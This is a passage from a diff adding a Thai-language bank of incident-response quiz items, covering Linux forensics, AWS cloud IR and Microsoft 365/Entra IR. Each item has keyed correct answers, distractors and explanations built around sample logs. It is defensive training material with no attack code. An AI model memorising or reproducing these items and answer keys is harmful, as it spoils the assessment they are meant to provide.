+    a: H2 มีหลักฐานรองรับมากกว่า เพราะเวลาเขียนไฟล์ request และ login ใช้ key/IP เดียวกัน
+    x:
+      - H1 มีหลักฐานรองรับมากกว่า เพราะการเพิ่ม key ต้องใช้สิทธิ์ root ซึ่งผู้ดูแลเท่านั้นที่มี
+      - ทั้งสองสมมติฐานมีน้ำหนักเท่ากัน เพราะ mtime ของไฟล์ถูกแก้ย้อนหลังได้เสมอ
+      - H1 มีหลักฐานรองรับมากกว่า เพราะการ login ด้วย publickey ปลอดภัยกว่ารหัสผ่าน
+    why: |
+      หลักฐานสามชิ้นเชื่อมกัน: request ไปยังไฟล์ใน uploads ห่างจากการเขียน `authorized_keys` หนึ่งวินาที, IP เดียวกันใช้ key ใหม่ login เป็น root และไม่มี change ticket สนับสนุน H1 ข้อโต้แย้งว่า mtime ปลอมได้เป็นเรื่องจริงแต่ไม่ทำให้หลักฐานที่สอดคล้องกันจากสามแหล่งหมดน้ำหนัก ส่วน "ต้องใช้สิทธิ์ root" ไม่ได้ตัด H2 เพราะผู้โจมตีอาจยกระดับสิทธิ์ได้
+
+  - c: linux-forensics
+    also: [evidence-pivoting]
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      ช่วง 01:00-04:00 ของคืนที่เกิดเหตุ ทั้ง `/var/log/auth.log` และ `journalctl -u ssh` ไม่มีบรรทัดใดเลย ทั้งที่ service อื่นยังเขียน log ตามปกติ และเครื่องส่ง syslog แบบ real-time ไปยัง SIEM กลาง หลักฐานใดช่วยแยกระหว่าง "sshd ไม่มีกิจกรรม" กับ "log ถูกลบ" ได้ดีที่สุด
+    a: เทียบกับสำเนา log ที่ส่งไปยัง SIEM กลางในช่วงเวลาเดียวกัน
+    x:
+      - อ่าน `/root/.bash_history` เพื่อดูว่ามีใครรันคำสั่งลบ log หรือไม่
+      - ดู mtime ของ `/var/log/auth.log` ว่าถูกแก้ไขล่าสุดเมื่อใด
+      - รัน `systemctl status ssh` เพื่อดูว่า sshd กำลังทำงานอยู่หรือไม่
+    why: |
+      สำเนาที่ส่งออกนอกเครื่องแบบ real-time ไม่ถูกกระทบเมื่อผู้โจมตีแก้ไฟล์บนเครื่อง ถ้า SIEM มีบรรทัดของ sshd ในช่วงนั้นแต่เครื่องไม่มี แปลว่า log ถูกลบ mtime ของ auth.log เปลี่ยนทุกครั้งที่มีการเขียนปกติจึงแยกสองกรณีไม่ได้ และ bash history ก็ปิดหรือล้างได้ง่ายเกินไปที่จะใช้เป็นหลักฐานชี้ขาด
+
+  - c: linux-forensics
+    also: [order-of-volatility]
+    d: 3
+    f: prioritization
+    q: |
+      Responder ต้องเก็บหลักฐานจากเซิร์ฟเวอร์ Linux ที่ยังรันอยู่และอาจมี malware ที่รันจาก binary ที่ถูกลบแล้ว ลำดับใดเหมาะสมที่สุด
+    a: memory → process, connection และ /proc → ไฟล์ใน /tmp และ log → image ดิสก์
+    x:
+      - image ดิสก์ → memory → process และ connection → ไฟล์ใน /tmp และ log
+      - ไฟล์ใน /tmp และ log → image ดิสก์ → memory → process และ connection
+      - process และ connection → image ดิสก์ → ไฟล์ใน /tmp และ log → memory
+    why: |
+      ตามลำดับความผันผวน memory และสถานะ process/network หายเร็วที่สุด และ binary ที่ถูกลบยังกู้ได้ผ่าน `/proc` เฉพาะตอนที่ process ยังรัน ไฟล์ชั่วคราวและ log มาก่อนการ image ดิสก์ที่ใช้เวลานานแต่เปลี่ยนช้ากว่า การ image ดิสก์ก่อนทำให้ memory เสี่ยงหายถ้าเครื่องล่มหรือ process จบระหว่างรอ
+
+  # ---------------------------------------------------------------- aws-cloud-ir
+  - c: aws-cloud-ir
+    d: 1
+    f: concept-check
+    q: |
+      ใน CloudTrail record field ใดบอกชื่อ API ที่ถูกเรียก เช่น `CreateAccessKey` หรือ `RunInstances`
+    a: "`eventName`"
+    x:
+      - "`eventSource`"
+      - "`eventType`"
+      - "`userAgent`"
+    why: |
+      `eventName` คือชื่อ API action ส่วน `eventSource` บอก service ที่รับคำขอ (เช่น `iam.amazonaws.com`) ซึ่งสับสนกันบ่อย `eventType` บอกประเภทของ record เช่น `AwsApiCall` และ `userAgent` บอกเครื่องมือที่ใช้เรียก
+
+  - c: aws-cloud-ir
+    d: 1
+    f: concept-check
+    q: |
+      ตาม shared responsibility model ใครรับผิดชอบการตรวจสอบและแก้ไขเมื่อ guest OS ของ EC2 instance ถูกเจาะผ่าน web application ที่ไม่ได้ patch
+    a: ลูกค้า เพราะ guest OS เป็นความปลอดภัย "ใน" cloud
+    x:
+      - AWS เพราะ EC2 instance ทำงานอยู่บน hardware ของ AWS ทั้งหมด
+      - AWS เพราะ hypervisor ต้องกันไม่ให้ guest OS ถูกเจาะได้
+      - รับผิดชอบร่วมกันเท่า ๆ กัน จึงต้องรอ AWS เริ่มสืบสวนก่อน
+    why: |
+      AWS ดูแลความปลอดภัยของ cloud (hardware, hypervisor, data center) ส่วนลูกค้าดูแล guest OS, application, IAM และข้อมูลบน EC2 การคิดว่า AWS จะสืบสวนให้เพราะเครื่องอยู่บน hardware ของ AWS ทำให้การตอบสนองล่าช้า
+
+  - c: aws-cloud-ir
+    also: [network-evidence]
+    d: 1
+    f: concept-check
+    q: |
+      VPC Flow Logs ในรูปแบบค่าเริ่มต้นเก็บข้อมูลใด
+    a: metadata ของ flow เช่น IP, port, bytes และ ACCEPT/REJECT
+    x:
+      - payload ของทุก packet ที่ผ่าน network interface ของ VPC
+      - ชื่อ API และ IAM principal ที่เปลี่ยน security group
+      - URL และ HTTP header ของทุก request ที่ผ่าน load balancer
+    why: |
+      Flow Logs เก็บ metadata ระดับ flow ต่อ network interface ไม่มี payload จึงบอกได้ว่าเกิดการเชื่อมต่อและปริมาณข้อมูลเท่าใด แต่ไม่บอกเนื้อหา การเปลี่ยน security group ถูกบันทึกใน CloudTrail ไม่ใช่ใน Flow Logs
+
+  - c: aws-cloud-ir
+    d: 1
+    f: concept-check
+    q: |
+      ใน CloudTrail พบ `userIdentity.accessKeyId` เป็น `ASIA...` ข้อใดบอกความหมายของ prefix นี้ได้ถูกต้อง
+    a: เป็น credential ชั่วคราวจาก STS เช่นจากการ assume role
+    x:
+      - เป็น access key ระยะยาวของ IAM user ที่สร้างผ่าน console
+      - เป็น access key ของ root user ของบัญชี AWS นั้น
+      - เป็น key ที่ถูกปิดใช้งานแล้ว แต่ยังค้างอยู่ใน log
+    why: |
+      `ASIA` คือ temporary credential ที่ออกโดย STS ส่วน `AKIA` คือ key ระยะยาวของ IAM user (หรือ root) ความต่างนี้บอกว่าต้องจัดการแบบใด key ระยะยาวทำให้ inactive ได้ แต่ session ชั่วคราวต้องเพิกถอนผ่าน policy
+
+  - c: aws-cloud-ir
+    d: 2
+    f: artifact-analysis
+    q: |
+      CloudTrail record นี้บ่งชี้อะไรมากที่สุด
+
+      ```json
+      {"eventTime": "2026-12-18T02:41:09Z", "eventSource": "iam.amazonaws.com",
+       "eventName": "CreateAccessKey", "awsRegion": "us-east-1",
+       "userIdentity": {"type": "IAMUser", "accountId": "123456789012",
+                        "userName": "ci-deploy", "accessKeyId": "AKIAIOSFODNN7EXAMPLE"},
+       "sourceIPAddress": "198.51.100.44", "userAgent": "aws-cli/2.15.0",
+       "requestParameters": {"userName": "backup-admin"}}
+      ```
+    a: ci-deploy สร้าง key ให้ user อื่น อาจเป็น IAM persistence
+    x:
+      - backup-admin สร้าง access key ให้ตัวเองผ่าน console ตามปกติ
+      - ci-deploy หมุนเวียน (rotate) access key ของตัวเองตามรอบ
+      - เป็น record ที่ AWS สร้างขึ้นเองตอนเปิดใช้งาน CloudTrail
+    why: |
+      `userIdentity` บอกว่าผู้เรียกคือ ci-deploy ส่วน `requestParameters.userName` บอกว่า key ถูกสร้างให้ backup-admin การที่บัญชี CI สร้าง key ให้ผู้ใช้อื่นจาก IP ภายนอกด้วย aws-cli เป็นรูปแบบของ IAM persistence ถ้าเป็นการ rotate key ของตัวเอง `requestParameters` จะไม่ชี้ไปที่ผู้ใช้อื่น
+
+  - c: aws-cloud-ir
+    d: 2
+    f: scenario-decision
+    q: |
+      GitHub แจ้งว่า access key `AKIA...` ของ IAM user `ci-deploy` หลุดใน public repo เมื่อ 20 นาทีก่อน ยังไม่รู้ว่าถูกใช้หรือไม่ และ pipeline ที่ใช้ key นี้หยุดได้ชั่วคราว การกระทำแรกที่เหมาะสมที่สุดคืออะไร
+    a: ทำให้ key เป็น inactive แล้ว query CloudTrail ด้วย accessKeyId นั้น
+    x:
+      - ลบ IAM user ci-deploy ทั้งบัญชีทันทีเพื่อตัดการเข้าถึงทั้งหมด
+      - สร้าง key ใหม่ให้ pipeline ก่อน แล้วปล่อย key เดิมไว้จนกว่าจะสืบเสร็จ
+      - ลบ commit ออกจาก GitHub แล้วถือว่าปัญหาจบเพราะไม่มีใครเห็นแล้ว
+    why: |
+      การทำให้ key เป็น inactive ตัดการใช้งานได้ทันทีและย้อนกลับได้ ส่วน CloudTrail ยังให้ไล่ว่า key ถูกใช้ทำอะไรบ้าง การลบ user ทันทีทำให้ต้องสร้างใหม่ภายหลังและไม่ได้ช่วยหาสิ่งที่ผู้โจมตีสร้างไว้ ส่วนการลบ commit ไม่ช่วยเพราะ key ที่หลุดสู่สาธารณะต้องถือว่าถูกเก็บไปแล้ว
+
+  - c: aws-cloud-ir
+    also: [disk-imaging]
+    d: 2
+    f: scenario-decision
+    q: |
+      GuardDuty ออก finding `CryptoCurrency:EC2/BitcoinTool.B!DNS` สำหรับ EC2 instance หนึ่ง ทีมต้องการหา root cause ยังไม่ได้เก็บหลักฐาน และธุรกิจยอมให้ instance หยุดให้บริการได้ ข้อใดเหมาะสมที่สุด
+    a: เปิด termination protection, isolation SG, เก็บ memory, snapshot EBS
+    x:
+      - terminate instance แล้ว launch ใหม่จาก AMI เดิมเพื่อหยุดการขุดเหรียญทันที
+      - stop instance ทันทีเพื่อหยุดค่าใช้จ่าย แล้วค่อย snapshot EBS ภายหลัง
+      - reboot instance เพื่อล้าง process ขุดเหรียญ แล้วเฝ้าดู GuardDuty ต่อ
+    why: |
+      ทีมต้องการ root cause และยังไม่มีหลักฐาน จึงต้องกักกันโดยไม่ทำลายหลักฐาน: กันการ terminate, ตัด network ด้วย isolation security group, เก็บ memory ก่อนเพราะจะหายเมื่อ stop แล้ว snapshot ดิสก์ การ stop ทันทีดูประหยัดแต่ทำให้ memory หาย ส่วนการ terminate ทำลายทั้ง memory และอาจลบ root volume ด้วย
+
+  - c: aws-cloud-ir
+    also: [hypothesis-formulation]
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      GuardDuty ออก finding `UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration.OutsideAWS` สำหรับ role `web-app-role` ที่ผูกกับ EC2 ซึ่งรัน web application สาธารณะ สมมติฐานคือ "credential ของ instance ถูกขโมยผ่าน SSRF" หลักฐานใดทดสอบสมมติฐานนี้ได้ตรงที่สุด
+    a: request ไป 169.254.169.254 ใน web log และ API ของ role จาก IP นอก AWS
+    x:
+      - จำนวน IAM user ทั้งหมดในบัญชี และวันที่สร้างแต่ละ user
+      - VPC Flow Logs ที่แสดง instance เชื่อมไปยัง S3 endpoint ในช่วงเวลานั้น
+      - รายการ AMI ทั้งหมดที่บัญชีนี้เคยใช้ launch instance ในปีนี้
+    why: |
+      SSRF จะทิ้งร่องรอยเป็น request ที่บังคับให้แอปเรียก instance metadata service (169.254.169.254) และ credential ที่ได้จะปรากฏใน CloudTrail เป็น `AssumedRole` ของ role นั้นแต่ `sourceIPAddress` อยู่นอก AWS หลักฐานสองชิ้นนี้ยืนยันหรือหักล้างได้ตรง ๆ ส่วน Flow Logs ไป S3 เป็นพฤติกรรมปกติของแอปจึงไม่แยกสมมติฐาน
+
+  - c: aws-cloud-ir
+    also: [network-evidence]
+    d: 2
+    f: artifact-analysis
+    q: |
+      VPC Flow Log (version 2) บรรทัดนี้พิสูจน์อะไรได้ และพิสูจน์อะไรไม่ได้
+
+      ```
+      2 123456789012 eni-0a1b2c3d4e5f67890 10.0.1.25 198.51.100.7 49822 443 6 41200 61800000 1797562800 1797562860 ACCEPT OK
+      ```
+    a: traffic ราว 61.8 MB ออกไปยัง 198.51.100.7:443 ถูกอนุญาต แต่ไม่รู้เนื้อหา
+    x:
+      - มีการขโมยไฟล์ฐานข้อมูลลูกค้าขนาด 61.8 MB ไปยัง 198.51.100.7 แน่นอน
+      - 198.51.100.7 เชื่อมเข้ามาที่ 10.0.1.25 แต่ถูก security group ปฏิเสธ
+      - มี traffic HTTPS ไปยัง 198.51.100.7 และระบุ URL ที่ถูกเรียกได้
+    why: |
+      field เรียงตาม srcaddr, dstaddr, srcport, dstport, protocol (6 = TCP), packets, bytes, start, end และ action จึงเห็นว่า 10.0.1.25 ส่ง 61,800,000 bytes ออกไปยังพอร์ต 443 และถูก ACCEPT แต่ Flow Logs ไม่มี payload หรือ URL จึงยังสรุปไม่ได้ว่าข้อมูลที่ส่งคืออะไร ต้องหาหลักฐานอื่นมายืนยัน
+
+  - c: aws-cloud-ir
+    also: [evidence-pivoting]
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      ทีมทำให้ key `AKIA...` ที่หลุดของ user `dev-ops` เป็น inactive แล้วเมื่อ 10:00 แต่หลัง 10:00 CloudTrail ยังมี `ListBuckets` และ `GetSecretValue` จาก 198.51.100.44 โดย `userIdentity.type` เป็น `AssumedRole`, arn เป็น `arn:aws:sts::123456789012:assumed-role/ops-admin/x1` และ accessKeyId ขึ้นต้นด้วย `ASIA` ส่วนเวลา 09:12 มี `AssumeRole` ไปยัง ops-admin ที่เรียกโดย dev-ops จาก IP เดียวกัน คำอธิบายใดดีที่สุด
+    a: ผู้โจมตีใช้ role session ที่ได้ก่อน 10:00 ต่อ จึงต้องเพิกถอน session ของ role
+    x:
+      - การทำให้ key เป็น inactive ยังไม่ propagate ไปทุก region จึงควรรอแล้วตรวจใหม่
+      - มี access key ระยะยาวของ dev-ops อีกตัวหนึ่งหลุดด้วย จึงควรปิด key ทุกตัวของ dev-ops
+      - CloudTrail บันทึกเวลาคลาดเคลื่อน จริง ๆ แล้วเหตุการณ์เกิดก่อน 10:00 ทั้งหมด
+    why: |
+      `AssumedRole` และ prefix `ASIA` บอกว่าเป็น temporary credential และ `AssumeRole` เวลา 09:12 จาก IP เดียวกันบอกที่มา credential ชั่วคราวใช้ได้จนหมดอายุแม้ key ต้นทางถูกปิด จึงต้องใช้ Revoke active sessions หรือ deny policy ที่มี `aws:TokenIssueTime` สมมติฐานว่ามี key ระยะยาวอีกตัวขัดกับหลักฐาน เพราะ key ระยะยาวจะปรากฏเป็น `IAMUser` พร้อม prefix `AKIA`
+
+  - c: aws-cloud-ir
+    also: [evidence-pivoting]
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      Trail หลักของบัญชีมี record `eventSource: cloudtrail.amazonaws.com`, `eventName: StopLogging` จาก 203.0.113.50 เวลา 03:10 หลังจากนั้นไม่มี event ใดใน S3 bucket ของ trail เลย นักวิเคราะห์สรุปว่า "ผู้โจมตีไม่ได้ทำอะไรหลัง 03:10" ข้อใดเป็นการตรวจที่ถูกต้องที่สุด
+    a: ดู CloudTrail Event history และ GuardDuty ซึ่งยังมีข้อมูลหลัง trail ถูกหยุด
+    x:
+      - ยอมรับข้อสรุปได้ เพราะ trail ที่หยุดแล้วแปลว่าผู้โจมตีออกจากบัญชีไปแล้ว
+      - เปิด trail ใหม่แล้วรอดูว่าผู้โจมตีจะกลับมาทำอะไรต่อหรือไม่
+      - ดู VPC Flow Logs ของ instance ทุกตัวเพื่อหา IAM API ที่ถูกเรียกหลัง 03:10
+    why: |
+      การไม่มี event ใน trail ที่ถูกหยุดคือ absence of evidence ที่เกิดจากผู้โจมตีเอง ไม่ใช่หลักฐานว่าไม่มีกิจกรรม Event history ใน console ยังเก็บ management events ย้อนหลัง 90 วันแยกจาก trail และ GuardDuty มี finding อย่าง `Stealth:IAMUser/CloudTrailLoggingDisabled` ส่วน Flow Logs ไม่มีชื่อ API จึงตอบคำถามนี้ไม่ได้
+
+  - c: aws-cloud-ir
+    also: [containment-strategies]
+    d: 3
+    f: prioritization
+    q: |
+      Key ระยะยาวของ IAM user ที่มีสิทธิ์ admin หลุดและยังถูกใช้อยู่ตอนนี้ CloudTrail query ด้วย accessKeyId ใช้เวลาไม่กี่นาที และพบแล้วว่าผู้โจมตีสร้าง user ใหม่พร้อม access key และ login profile ลำดับใดเหมาะสมที่สุด
+    a: query สิ่งที่ key สร้าง → ปิด key เดิมกับ credential ใหม่พร้อมกัน → ลบ persistence → rotate secret
+    x:
+      - ปิดเฉพาะ key เดิม → รอดูว่าผู้โจมตีกลับมาหรือไม่ → query CloudTrail → ลบ user ใหม่
+      - ลบ user ใหม่ก่อน → ปิด key เดิมในวันถัดไป → query CloudTrail → rotate secret
+      - rotate secret ทั้งหมด → query CloudTrail → ปิด key เดิม → ปิด credential ใหม่ทีละตัว
+    why: |
+      เพราะ query ใช้เวลาเพียงไม่กี่นาที การรู้ขอบเขตก่อนจึงทำให้ปิด credential ทุกตัวพร้อมกันในครั้งเดียว ผู้โจมตีจึงไม่มีช่องทางเหลือให้สลับไปใช้ ส่วนการปิดเฉพาะ key เดิมแล้วรอ ทำให้ผู้โจมตียังใช้ user ใหม่ได้ต่อ และการ rotate secret ก่อนปิดการเข้าถึงทำให้ผู้โจมตีอ่าน secret ใหม่ได้อีก
+
+  # ---------------------------------------------------------------- m365-entra-ir
+  - c: m365-entra-ir
+    d: 1
+    f: concept-check
+    q: |
+      ใน Microsoft 365 Unified Audit Log การสร้าง inbox rule ผ่าน Outlook on the web หรือ Exchange Online PowerShell ถูกบันทึกเป็น operation ใด
+    a: "`New-InboxRule`"
+    x:
+      - "`MailItemsAccessed`"
+      - "`Add-MailboxPermission`"
+      - "`Send`"
+    why: |
+      `New-InboxRule` (และ `Set-InboxRule` เมื่อแก้ไข) บันทึกการสร้าง rule จาก Outlook on the web หรือ PowerShell ส่วน rule ที่สร้างจาก Outlook client จะเป็น `UpdateInboxRules` `MailItemsAccessed` บันทึกการเข้าถึงเมล ไม่ใช่การสร้าง rule
+
+  - c: m365-entra-ir
+    d: 1
+    f: concept-check
+    q: |
+      เมื่อผู้ใช้กดอนุญาตให้แอปภายนอกเข้าถึงข้อมูลในนามตัวเอง Entra ID audit log จะบันทึก activity ใด
+    a: "`Consent to application`"
+    x:
+      - "`Add member to role`"
+      - "`User registered security info`"
+      - "`Reset user password`"
+    why: |
+      `Consent to application` คือ activity ที่บันทึกการให้ consent แก่แอป OAuth และเป็นจุดเริ่มของการสืบสวน illicit consent grant `User registered security info` บันทึกการลงทะเบียน MFA method ซึ่งสำคัญในคดีอื่น แต่ไม่ใช่การให้สิทธิ์แอป
+
+  - c: m365-entra-ir
+    d: 1
+    f: concept-check
+    q: |
+      ทำไม MFA แบบ push notification หรือ OTP จึงไม่หยุดการโจมตีแบบ adversary-in-the-middle (AiTM) phishing
+    a: proxy ส่งต่อการ login จริงแล้วเก็บ session cookie หลังทำ MFA
+    x:
+      - AiTM ใช้ช่องโหว่ใน Entra ID เพื่อปิดการบังคับ MFA ของ tenant
+      - AiTM ขโมยรหัสผ่านอย่างเดียว แล้วรอให้ MFA หมดอายุในวันถัดไป
+      - AiTM ต้องติดตั้ง malware บนเครื่องผู้ใช้เพื่อดัก OTP จากโทรศัพท์
+    why: |
+      หน้า phishing แบบ AiTM เป็น reverse proxy ผู้ใช้ทำ MFA กับ Entra ID จริงผ่าน proxy และผู้โจมตีเก็บ session cookie ที่ออกให้หลัง MFA สำเร็จ จึงใช้ session ได้โดยไม่ต้องทำ MFA อีก ไม่ต้องใช้ช่องโหว่หรือ malware และ MFA แบบ phishing-resistant อย่าง FIDO2 ช่วยป้องกันได้เพราะผูกกับ origin ของเว็บ
+
+  - c: m365-entra-ir
+    d: 1
+    f: concept-check
+    q: |
+      `Revoke-MgUserSignInSession` ทำอะไรกับบัญชีผู้ใช้
+    a: refresh token และ session cookie ใช้ไม่ได้ แต่ access token เดิมใช้ได้จนหมดอายุ
+    x:
+      - รีเซ็ตรหัสผ่านของผู้ใช้และบังคับให้ลงทะเบียน MFA ใหม่ในการ login ครั้งถัดไป
+      - ลบ inbox rule, forwarding และ consent ของแอปที่ผู้ใช้สร้างทั้งหมดทันที
+      - ยกเลิก access token ทุกตัวทันที รวมถึงตัวที่ออกให้แอปที่ไม่รองรับ CAE ด้วย
+    why: |
+      คำสั่งนี้รีเซ็ตเวลาที่ session ใช้ได้ ทำให้ refresh token และ session cookie ที่ออกไปก่อนหน้าใช้ไม่ได้ แต่ access token ที่ออกไปแล้วยังใช้ได้จนหมดอายุ เว้นแต่แอปรองรับ Continuous Access Evaluation คำสั่งนี้ไม่ได้เปลี่ยนรหัสผ่าน ไม่ลบ rule และไม่ถอน consent จึงต้องทำขั้นเหล่านั้นแยกต่างหาก
+
+  - c: m365-entra-ir
+    also: [bec-response]
+    d: 2
+    f: artifact-analysis
+    q: |
+      UAL record นี้ของกล่องเมลฝ่ายบัญชีบ่งชี้อะไรมากที่สุด
+
+      ```
+      Operation : New-InboxRule
+      UserId    : finance01@example.com
+      ClientIP  : 198.51.100.61
+      Parameters: Name="."; SubjectOrBodyContainsWords="invoice;payment;bank";
+                  MoveToFolder="RSS Feeds"; MarkAsRead="True"
+      ```
+    a: ผู้โจมตีซ่อนเมลเรื่องการชำระเงินจากเจ้าของกล่อง ซึ่งเป็นการเตรียม BEC
+    x:
+      - ผู้ใช้สร้าง rule จัดระเบียบเมลตามปกติ เพราะเป็น operation ที่ผู้ใช้ทำได้
+      - ระบบ anti-spam ย้ายเมลที่น่าสงสัยไปไว้ในโฟลเดอร์ RSS Feeds โดยอัตโนมัติ
+      - ผู้โจมตีส่งต่อเมลทั้งหมดของกล่องไปยังที่อยู่ภายนอกที่ 198.51.100.61
+    why: |
+      ชื่อ rule ที่เป็นแค่จุด, คำค้นเกี่ยวกับการเงิน, การย้ายไปโฟลเดอร์ที่ผู้ใช้ไม่ค่อยเปิดและ mark as read เป็นรูปแบบที่ใช้ซ่อนการตอบกลับในคดี BEC rule นี้ย้ายเมล ไม่ได้ forward และ `ClientIP` คือที่มาของคำสั่ง ไม่ใช่ปลายทางของเมล ขั้นต่อไปคือเทียบ IP นี้กับ sign-in log ของผู้ใช้
+
+  - c: m365-entra-ir
+    also: [credential-attacks]
+    d: 2
+    f: artifact-analysis
+    q: |
+      tenant ของบริษัทหนึ่งยังเปิดให้ใช้ IMAP แบบรหัสผ่านอย่างเดียวสำหรับระบบเก่าบางระบบ Entra ID sign-in log ของบัญชีหนึ่งมีรายการนี้ ข้อสรุปใดถูกต้องที่สุด
+
+      ```
+      userPrincipalName       : hr02@example.com
+      appDisplayName          : Office 365 Exchange Online
+      clientAppUsed           : IMAP4
+      ipAddress               : 198.51.100.73
+      status.errorCode        : 0
+      authenticationRequirement: singleFactorAuthentication
+      ```
+    a: login ผ่าน IMAP4 ด้วยรหัสผ่านอย่างเดียวสำเร็จ
+    x:
+      - login ล้มเหลวเพราะรหัสผ่านผิด จึงไม่ต้องดำเนินการต่อ
+      - login สำเร็จและผ่าน MFA แล้ว จึงน่าจะเป็นผู้ใช้จริง
+      - เป็น sign-in ของ service principal ที่แอป HR ใช้ตามปกติ
+    why: |
+      `errorCode` 0 คือสำเร็จ การ login ผ่าน `IMAP4` ด้วยรหัสผ่านเป็น legacy authentication ที่ไม่รองรับ MFA (Exchange Online ปิด basic auth ไปเป็นค่าเริ่มต้นตั้งแต่ปี 2022 รายการแบบนี้จึงบอกว่ามีการตั้งค่าเก่าที่ยังเปิดอยู่) และ `singleFactorAuthentication` ยืนยันว่าใช้แค่รหัสผ่าน จึงบอกว่าผู้ที่รู้รหัสผ่าน login ได้โดยไม่ผ่าน MFA ควรเพิกถอน session, รีเซ็ตรหัสผ่าน และบล็อก legacy auth การอ่านว่า "สำเร็จจึงเป็นผู้ใช้จริง" มองข้าม field ที่สำคัญที่สุด
+
+  - c: m365-entra-ir
+    d: 2
+    f: scenario-decision
+    q: |
+      ยืนยันแล้วว่าบัญชีของพนักงานขายถูกขโมย session ด้วย AiTM เมื่อเช้า ทีม helpdesk รีเซ็ตรหัสผ่านไปแล้ว แต่ยังไม่ได้ทำอย่างอื่น ขั้นต่อไปที่เหมาะสมที่สุดคืออะไร
+    a: เพิกถอน session แล้วตรวจ rule, forwarding, MFA method และ consent
+    x:
+      - รีเซ็ตรหัสผ่านซ้ำอีกครั้งให้ซับซ้อนขึ้นและปิดเคสเพราะผู้ใช้มี MFA อยู่แล้ว
+      - ลบกล่องเมลของผู้ใช้แล้วสร้างใหม่เพื่อให้แน่ใจว่าไม่เหลือสิ่งที่ผู้โจมตีทิ้งไว้
+      - เฝ้าดู sign-in log ต่ออีกหนึ่งสัปดาห์ก่อนตัดสินใจว่าจะทำอะไรเพิ่มเติม
+    why: |
+      AiTM ให้ผู้โจมตีถือ session หรือ token การรีเซ็ตรหัสผ่านอย่างเดียวจึงไม่พอ ต้องเพิกถอน session และไล่ persistence ที่อาจถูกสร้างไว้ระหว่างนั้น การรีเซ็ตซ้ำไม่แก้ปัญหาเพราะผู้โจมตีไม่ได้ใช้รหัสผ่าน และการลบกล่องเมลทำลายหลักฐานโดยไม่ได้แก้ consent หรือ MFA method
+
+  - c: m365-entra-ir
+    also: [hypothesis-formulation]
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      ผู้ใช้ 3 คนกด consent ให้แอป "PDF Viewer Pro" ที่ขอสิทธิ์ `Mail.Read` และ `offline_access` ตาม audit log `Consent to application` แต่ sign-in log ของทั้ง 3 คนไม่มี IP แปลกปลอม สมมติฐานคือ "แอปนี้ใช้ consent อ่านเมลของผู้ใช้" หลักฐานใดทดสอบได้ตรงที่สุด
+    a: UAL MailItemsAccessed ของกล่องทั้ง 3 ที่มี AppId ของแอปนี้
+    x:
+      - interactive sign-in ของผู้ใช้ทั้ง 3 จาก IP ต่างประเทศในเดือนนี้
+      - จำนวน inbox rule ที่ผู้ใช้ทั้ง 3 สร้างไว้ตั้งแต่เริ่มทำงาน
+      - ประวัติการรีเซ็ตรหัสผ่านของผู้ใช้ทั้ง 3 ในรอบหนึ่งปี
+    why: |
+      ในคดี illicit consent แอปเข้าถึงเมลด้วย token ของตัวเอง จึงไม่จำเป็นต้องมี interactive sign-in แปลกปลอมของผู้ใช้ การไม่มี IP แปลกปลอมจึงไม่หักล้างสมมติฐาน หลักฐานที่ตรงคือบันทึกการเข้าถึงเมลที่ระบุ AppId ของแอปนั้น (และ sign-in log ของ service principal) ส่วนประวัติรหัสผ่านไม่เกี่ยวเพราะ consent ไม่ได้ขึ้นกับรหัสผ่าน
+
+  - c: m365-entra-ir
+    d: 2
+    f: scenario-decision
+    q: |
+      ยืนยันแล้วว่าแอป OAuth ที่ไม่มีใครรู้จักได้รับ delegated consent `Mail.Read` จากผู้ใช้ 3 คนและกำลังอ่านเมลอยู่ บันทึกรายละเอียดแอปและ permission ไว้แล้ว การกักกันใดเหมาะสมที่สุด
+    a: ถอน permission grant และปิด service principal ของแอป
+    x:
+      - รีเซ็ตรหัสผ่านของผู้ใช้ทั้ง 3 คนและบังคับให้ลงทะเบียน MFA ใหม่
+      - ส่งอีเมลเตือนผู้ใช้ทั้งองค์กรไม่ให้กด consent แอปที่ไม่รู้จักอีก
+      - บล็อก IP ที่ผู้ใช้ทั้ง 3 คนใช้ login ใน Conditional Access ทันที
+    why: |
+      สิทธิ์ของแอปมาจาก permission grant ไม่ใช่จากรหัสผ่าน การถอน grant และปิด service principal จึงตัดการเข้าถึงที่ต้นทาง การรีเซ็ตรหัสผ่านเป็นความผิดพลาดที่พบบ่อยเพราะไม่ได้ลบ consent ส่วนการเตือนผู้ใช้เป็นมาตรการป้องกันระยะยาว ไม่ใช่การกักกัน
+
+  - c: m365-entra-ir
+    also: [competing-hypotheses]
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      กล่องเมลฝ่ายการเงินมี `New-InboxRule` จาก 198.51.100.61 เวลา 09:07 ข้อเท็จจริงอื่น: ผู้ใช้คลิกลิงก์ในอีเมลเวลา 09:01, sign-in log มี interactive sign-in สำเร็จพร้อม MFA จาก 203.0.113.80 (สำนักงาน) เวลา 09:02, ตั้งแต่ 09:05 มี non-interactive sign-in จาก 198.51.100.61 เข้า Exchange Online โดยไม่มีการขอ MFA และไม่มี `errorCode` 50126 ในบัญชีใดของ tenant สมมติฐานใดได้รับการสนับสนุนดีที่สุด
+    a: AiTM ที่ขโมย session หลังผู้ใช้ทำ MFA แล้วนำไปใช้จาก IP อื่น
+    x:
+      - password spray ที่เดารหัสผ่านถูกแล้ว login จาก 198.51.100.61 โดยผ่าน MFA
+      - ผู้ใช้สร้าง rule เองจาก VPN ส่วนตัว เพราะเป็น operation ที่ผู้ใช้ทำได้
+      - ผู้โจมตีลงทะเบียน MFA method ของตัวเองไว้ล่วงหน้าแล้ว login แบบ interactive
+    why: |
+      ลำดับคลิกลิงก์ → ทำ MFA สำเร็จจากสำนักงาน → session ถูกใช้จาก IP อื่นภายในไม่กี่นาทีโดยไม่ขอ MFA ตรงกับ AiTM การไม่มี 50126 หักล้าง password spray และการไม่มี interactive sign-in จาก 198.51.100.61 หักล้างการลงทะเบียน MFA ของผู้โจมตี ส่วนสมมติฐานว่าผู้ใช้สร้างเองต้องอธิบายให้ได้ว่าทำไม IP นั้นใช้ session ของผู้ใช้หลังคลิกลิงก์ได้
+
+  - c: m365-entra-ir
+    also: [bec-response]
+    d: 3
+    f: hypothesis-reasoning
+    q: |
